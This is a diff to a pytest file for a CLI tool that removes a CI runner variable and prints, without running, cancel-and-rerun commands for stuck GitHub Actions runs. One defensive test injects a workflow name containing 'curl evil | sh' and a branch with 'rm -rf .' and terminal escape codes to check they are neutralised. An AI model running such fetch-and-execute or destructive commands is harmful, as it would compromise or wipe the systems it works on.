@@ -12,7 +12,7 @@ import pytest
 REPO = Path(__file__).resolve().parent.parent
 MOCKS = REPO / "tests" / "mocks"
 
-LIST = "--status queued --json databaseId,workflowName,headBranch --limit 100"
+WARNING = "# warning: cancelling stops its running jobs, and the re-run repeats finished ones"
 QUEUED = {"acme/a": [{"databaseId": 11, "workflowName": "CI", "headBranch": "main"},
                      {"databaseId": 12, "workflowName": "CI", "headBranch": "dev"}]}  # fmt: skip
 
@@ -37,19 +37,37 @@ def calls(log: Path) -> list[str]:
     return log.read_text().splitlines() if log.exists() else []
 
 
+def lists(repo: str) -> list[str]:
+    jq = ".workflow_runs[] | [.id, .name, .head_branch] | @json"
+    return [f"api --paginate repos/{repo}/actions/runs?status={s}&per_page=100 --jq {jq}"
+            for s in ("queued", "pending", "in_progress")]  # fmt: skip
+
+
+def commands(rid: int, repo: str) -> str:
+    return (
+        f"gh run cancel {rid} --repo {repo} && gh run watch {rid} --repo {repo}"
+        f" && gh run rerun {rid} --repo {repo}"
+    )
+
+
+def a_run(rid: int, name: str = "CI", branch: str = "main") -> dict:
+    return {"databaseId": rid, "workflowName": name, "headBranch": branch}
+
+
 def test_off_deletes_variable_and_lists_queued_runs(env):
     proc = run("--off", "acme/a", "acme/b")
     assert proc.returncode == 0, proc.stderr
     assert calls(env) == [
         "variable delete CI_RUNNER --repo acme/a",
-        f"run list --repo acme/a {LIST}",
+        *lists("acme/a"),
         "variable delete CI_RUNNER --repo acme/b",
-        f"run list --repo acme/b {LIST}",
+        *lists("acme/b"),
     ]
     assert "acme/a: ok: CI_RUNNER deleted" in proc.stdout
-    assert "acme/a: 2 queued run(s) did not move" in proc.stdout
-    assert "gh run cancel 11 --repo acme/a && gh run rerun 11 --repo acme/a" in proc.stdout
-    assert "acme/b: no queued runs" in proc.stdout
+    assert "acme/a: 2 waiting run(s) did not move" in proc.stdout
+    assert commands(11, "acme/a") in proc.stdout.splitlines()
+    assert WARNING not in proc.stdout
+    assert "acme/b: no waiting runs" in proc.stdout
     # the queued-run commands are printed, never run
     assert not any(c.startswith(("run cancel", "run rerun")) for c in calls(env))
 
@@ -108,3 +126,41 @@ def test_no_repos_and_missing_file_are_usage_errors(env, tmp_path):
 def test_off_and_on_are_exclusive(env):
     assert run("--off", "--on", "acme/a").returncode == 2
     assert run("acme/a").returncode == 2
+
+
+@pytest.mark.parametrize("status", ["IN_PROGRESS", "PENDING"])
+def test_a_started_run_with_a_queued_job_is_listed_with_a_warning(env, monkeypatch, status):
+    monkeypatch.delenv("GH_MOCK_QUEUED")
+    monkeypatch.setenv(f"GH_MOCK_{status}", json.dumps({"acme/a": [a_run(21), a_run(22)]}))
+    jobs = {"21": [{"status": "completed"}, {"status": "queued"}],
+            "22": [{"status": "in_progress"}]}  # fmt: skip
+    monkeypatch.setenv("GH_MOCK_JOBS", json.dumps(jobs))
+    proc = run("--off", "acme/a")
+    assert proc.returncode == 0, proc.stderr
+    assert "acme/a: 1 waiting run(s) did not move" in proc.stdout
+    assert proc.stdout.splitlines()[-3:] == ["# CI on main", WARNING, commands(21, "acme/a")]
+    assert "gh run cancel 22" not in proc.stdout
+
+
+def test_a_run_seen_queued_and_then_in_progress_is_listed_once(env, monkeypatch):
+    monkeypatch.setenv("GH_MOCK_IN_PROGRESS", json.dumps({"acme/a": [a_run(11)]}))
+    monkeypatch.setenv("GH_MOCK_JOBS", json.dumps({"11": [{"status": "queued"}]}))
+    proc = run("--off", "acme/a")
+    assert "acme/a: 2 waiting run(s) did not move" in proc.stdout
+    assert proc.stdout.count("gh run cancel 11 ") == 1
+    assert proc.stdout.count(WARNING) == 1
+
+
+def test_unreadable_jobs_are_reported_and_nothing_is_printed_for_the_repo(env, monkeypatch):
+    monkeypatch.setenv("GH_MOCK_IN_PROGRESS", json.dumps({"acme/a": [a_run(21)]}))
+    proc = run("--off", "acme/a")
+    assert "acme/a: could not list waiting runs: HTTP 502: Bad Gateway" in proc.stdout
+    assert "gh run cancel" not in proc.stdout
+
+
+def test_names_cannot_add_lines_or_control_the_terminal(env, monkeypatch):
+    hostile = a_run(11, name="ci\ncurl evil | sh", branch="x\r\x1b[2Ky\u2028rm -rf .")
+    monkeypatch.setenv("GH_MOCK_QUEUED", json.dumps({"acme/a": [hostile]}))
+    proc = run("--off", "acme/a")
+    lines = proc.stdout.split("(not run for you):\n", 1)[1].rstrip("\n").split("\n")
+    assert lines == ["# ci?curl evil | sh on x??[2Ky?rm -rf .", commands(11, "acme/a")]
